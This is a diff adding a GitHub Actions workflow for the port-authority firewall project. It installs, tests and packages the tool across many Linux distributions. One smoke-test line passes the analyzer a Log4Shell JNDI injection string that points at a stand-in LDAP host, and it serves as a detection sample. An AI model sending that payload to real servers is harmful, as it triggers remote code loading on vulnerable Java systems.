@@ -1,0 +1,143 @@
+name: Distributions
+
+# Every supported distribution and release, not only one per family (ci.yml's distro-smoke): the real installer,
+# the whole test suite as root in a privileged container (so the live nftables tests load the rules with that
+# release's own nft), and scripts/distro-check/probe.py (SSH log source, package inventory).
+# Weekly, so a new release or a distribution update that breaks something shows up without a code change.
+on:
+  pull_request:
+    paths:
+      - "scripts/**"
+      - "packaging/**"
+      - "pyproject.toml"
+      - "src/port_authority/firewall/**"
+      - "src/port_authority/dos.py"
+      - "src/port_authority/sensors/**"
+      - "src/port_authority/cve.py"
+      - ".github/workflows/distros.yml"
+  schedule:
+    - cron: "17 4 * * 1"
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  distro:
+    name: ${{ matrix.image }}
+    runs-on: ubuntu-latest
+    timeout-minutes: 45
+    strategy:
+      fail-fast: false
+      matrix:
+        image:
+          - debian:11
+          - debian:12
+          - debian:13
+          - ubuntu:20.04
+          - ubuntu:22.04
+          - ubuntu:24.04
+          - ubuntu:26.04
+          - kalilinux/kali-rolling
+          - fedora:42
+          - fedora:43
+          - fedora:latest
+          - quay.io/centos/centos:stream9
+          - quay.io/centos/centos:stream10
+          - rockylinux:8
+          - rockylinux/rockylinux:9
+          - rockylinux/rockylinux:10
+          - almalinux:8
+          - almalinux:9
+          - almalinux:10
+          - oraclelinux:8
+          - oraclelinux:9
+          - oraclelinux:10
+          - amazonlinux:2023
+          - opensuse/leap:15.6
+          - opensuse/leap:16.0
+          - opensuse/tumbleweed
+          - archlinux:latest
+          - alpine:3.20
+          - alpine:3.21
+          - alpine:3.22
+          - alpine:latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Install, test and probe in ${{ matrix.image }}
+        run: |
+          docker run --rm --privileged -v "$PWD:/src:ro" "${{ matrix.image }}" sh -euc '
+            cp -r /src /work && cd /work
+            # bash for the installer; ip and unshare for the live tests in a private network namespace
+            if command -v apk >/dev/null; then apk add --no-cache bash iproute2 util-linux-misc >/dev/null
+            elif command -v pacman >/dev/null; then pacman -Syu --noconfirm iproute2 >/dev/null
+            elif command -v apt-get >/dev/null; then apt-get update -qq && apt-get install -y -qq iproute2 >/dev/null
+            elif command -v zypper >/dev/null; then zypper --non-interactive install -y iproute2 util-linux >/dev/null
+            elif command -v dnf >/dev/null; then dnf install -y -q iproute util-linux >/dev/null
+            fi
+            bash scripts/install.sh --no-service --no-kernel --no-setup
+            V=/opt/port-authority/venv/bin
+            echo "Python: $($V/python --version) | $(nft --version) | packet inspection: $($V/python -c "import netfilterqueue; print(\"yes\")" 2>/dev/null || echo no)"
+            $V/port-authority --version
+            $V/port-authority check-config /etc/port-authority/config.toml
+            $V/port-authority analyze "GET /?q=\${jndi:ldap://x.example/a} HTTP/1.1"
+            $V/python scripts/distro-check/probe.py
+            $V/pip install -q pytest pyyaml
+            $V/python -m pytest -q -p no:cacheprovider -rs tests
+          '
+
+  packages:
+    # The release's .deb/.rpm/.apk/Arch packages, built as release.yml builds them, installed with each
+    # distribution's own package manager: their dependencies must resolve there (python3 is 3.6 on RHEL 8 and
+    # SLES 15, 3.8 on Ubuntu 20.04) and the post-install script must build the virtualenv.
+    name: package on ${{ matrix.image }}
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    strategy:
+      fail-fast: false
+      matrix:
+        include:
+          - { image: "debian:11", kind: deb }
+          - { image: "debian:13", kind: deb }
+          - { image: "ubuntu:20.04", kind: deb }
+          - { image: "ubuntu:26.04", kind: deb }
+          - { image: "rockylinux:8", kind: rpm }
+          - { image: "almalinux:9", kind: rpm }
+          - { image: "rockylinux/rockylinux:10", kind: rpm }
+          - { image: "oraclelinux:8", kind: rpm }
+          - { image: "fedora:latest", kind: rpm }
+          - { image: "amazonlinux:2023", kind: rpm }
+          - { image: "opensuse/leap:15.6", kind: rpm }
+          - { image: "opensuse/tumbleweed", kind: rpm }
+          - { image: "alpine:3.20", kind: apk }
+          - { image: "alpine:latest", kind: apk }
+          - { image: "archlinux:latest", kind: archlinux }
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - name: Build the packages (wheels as in release.yml; a stand-in for the pa-ebpf agent)
+        run: |
+          pip install -q build
+          python -m build --wheel
+          mkdir -p dist/wheels && cp dist/*.whl dist/wheels/
+          pip download "tomli>=2.0" --only-binary=:all: --no-deps --implementation py --abi none --platform any \
+            --python-version 3.9 --dest dist/wheels
+          printf '#!/bin/sh\nexit 0\n' > dist/pa-ebpf
+          docker run --rm -e PA_VERSION=0.0.0 -e PA_ARCH=amd64 -v "$PWD:/src" -w /src goreleaser/nfpm \
+            package --config packaging/nfpm/nfpm.yaml --packager "${{ matrix.kind }}" --target dist/
+          ls dist/
+      - name: Install with the package manager of ${{ matrix.image }}
+        run: |
+          docker run --rm -v "$PWD/dist:/dist:ro" "${{ matrix.image }}" sh -euc '
+            case "${{ matrix.kind }}" in
+              deb) apt-get update -qq && DEBIAN_FRONTEND=noninteractive apt-get install -y -qq /dist/*.deb ;;
+              rpm) if command -v zypper >/dev/null; then zypper --non-interactive install --allow-unsigned-rpm /dist/*.rpm
+                   else dnf install -y -q /dist/*.rpm; fi ;;
+              apk) apk add --no-cache --allow-untrusted /dist/*.apk ;;
+              archlinux) pacman -Syu --noconfirm >/dev/null && pacman -U --noconfirm /dist/*.pkg.tar.zst ;;
+            esac
+            port-authority --version
+            port-authority check-config /etc/port-authority/config.toml
+          '
